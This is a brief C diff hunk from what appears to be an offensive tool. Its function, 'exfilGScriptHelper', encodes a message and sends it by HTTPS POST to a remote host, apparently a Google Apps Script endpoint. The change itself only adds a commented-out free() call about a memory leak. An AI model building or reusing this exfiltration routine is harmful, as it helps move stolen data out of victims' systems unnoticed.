@@ -8,6 +8,8 @@ void exfilGScriptHelper(char *message, char *scriptToken){
     char parameter[30000] = {0}; 
     snprintf(parameter, sizeof(parameter), "data=%s", encoded);
 
+    // free(encoded); // TODO: Stop all memory leaks from encoded
+
     POST_HTTPS(hostname, portNumber, path, parameter);
 }
 
